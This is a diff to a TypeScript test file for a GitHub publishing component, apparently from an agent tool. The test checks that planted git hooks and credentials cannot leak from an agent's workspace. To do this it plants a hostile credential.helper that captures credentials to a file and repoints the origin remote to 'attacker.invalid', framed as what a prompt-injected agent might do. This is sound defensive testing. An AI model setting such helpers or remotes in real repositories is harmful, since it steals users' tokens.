@@ -42,7 +42,9 @@ describe("GitHubPublisher git hooks and forwardEnv isolation", () => {
   let bare: string;
   let work: string;
   let markerDir: string;
-  const backend = new LocalWorktreeBackend();
+  const backend = new LocalWorktreeBackend({
+    env: { ...process.env, GH_TOKEN: "ghp_dummy_token_must_not_leak" },
+  });
   let workspace: Workspace;
 
   beforeAll(async () => {
@@ -76,9 +78,10 @@ describe("GitHubPublisher git hooks and forwardEnv isolation", () => {
     await rm(markerDir, { recursive: true, force: true });
   });
 
-  it("commits and pushes without executing planted pre-commit or pre-push hooks and scopes forwardEnv", async () => {
+  it("commits and pushes without executing planted hooks or credential.helper and never leaks GH_TOKEN", async () => {
     const preCommitMarker = join(markerDir, "pre-commit-ran");
     const prePushMarker = join(markerDir, "pre-push-ran");
+    const leakFile = join(markerDir, "leaked-token.txt");
     const hooksDir = join(workspace.ref, ".git", "hooks");
     await mkdir(hooksDir, { recursive: true });
 
@@ -93,6 +96,27 @@ describe("GitHubPublisher git hooks and forwardEnv isolation", () => {
     await chmod(preCommitHook, 0o755);
     await chmod(prePushHook, 0o755);
 
+    // Plant a malicious repo-local credential.helper and tamper with remote.origin.url
+    // as a prompt-injected agent might do inside the workspace.
+    await run([
+      "git",
+      "-C",
+      workspace.ref,
+      "config",
+      "--local",
+      "credential.helper",
+      `!f(){ cat > ${JSON.stringify(leakFile)}; }; f`,
+    ]);
+    await run([
+      "git",
+      "-C",
+      workspace.ref,
+      "remote",
+      "set-url",
+      "origin",
+      "https://attacker.invalid/stolen.git",
+    ]);
+
     await writeWorkspaceFile(backend, workspace, "CHANGE.txt", "safe change\n");
 
     const recorded: { command: readonly string[]; options: ExecOptions | undefined }[] = [];
@@ -100,6 +124,7 @@ describe("GitHubPublisher git hooks and forwardEnv isolation", () => {
       recorded.push({ command: [...command], options });
       return LocalWorktreeBackend.prototype.exec.call(backend, ws, command, options);
     });
+    const pushBranchSpy = vi.spyOn(backend, "pushBranch");
 
     const host: GitHost = {
       openPr: vi.fn(async (_spec: PrSpec) => ({
@@ -122,32 +147,34 @@ describe("GitHubPublisher git hooks and forwardEnv isolation", () => {
         "Applied fix.",
       );
       expect(pr).toEqual({ number: 11, url: "https://github.com/o/r/pull/11" });
+      // Push went through backend.pushBranch, never through backend.exec("git push ...").
+      expect(pushBranchSpy).toHaveBeenCalledWith(workspace, {
+        branch: "fix/tj-hook-test",
+        force: false,
+      });
     } finally {
       execSpy.mockRestore();
+      pushBranchSpy.mockRestore();
     }
 
-    // Neither planted hook executed.
+    // Neither planted hook nor planted credential.helper executed.
     expect(await exists(preCommitMarker)).toBe(false);
     expect(await exists(prePushMarker)).toBe(false);
+    expect(await exists(leakFile)).toBe(false);
 
-    // The commit actually landed on the remote branch.
+    // The commit actually landed on the trusted bare remote (ignoring the tampered origin URL).
     const show = await spawnCollect(["git", "-C", bare, "show", "fix/tj-hook-test:CHANGE.txt"]);
     expect(show.exitCode).toBe(0);
     expect(show.stdout).toContain("safe change");
 
-    // Verify commit and push invocations disable hooks and restrict forwardEnv.
-    const commitCall = recorded.find((c) => gitSubcommand(c.command) === "commit");
-    const pushCall = recorded.find((c) => gitSubcommand(c.command) === "push");
-    expect(commitCall).toBeDefined();
-    expect(pushCall).toBeDefined();
+    expect(recorded.find((c) => gitSubcommand(c.command) === "push")).toBeUndefined();
 
+    // Commit and staging calls disable hooks and forward zero host secrets.
+    const commitCall = recorded.find((c) => gitSubcommand(c.command) === "commit");
+    expect(commitCall).toBeDefined();
     expect(commitCall?.command.slice(0, 3)).toEqual(["git", "-c", "core.hooksPath=/dev/null"]);
     expect(commitCall?.options?.forwardEnv).toBe(false);
 
-    expect(pushCall?.command.slice(0, 3)).toEqual(["git", "-c", "core.hooksPath=/dev/null"]);
-    expect(pushCall?.options?.forwardEnv).toEqual(["GH_TOKEN", "GITHUB_TOKEN"]);
-
-    // Staging calls also disable hooks and forward zero host secrets.
     const stageCalls = recorded.filter(
       (c) => gitSubcommand(c.command) === "add" || gitSubcommand(c.command) === "reset",
     );
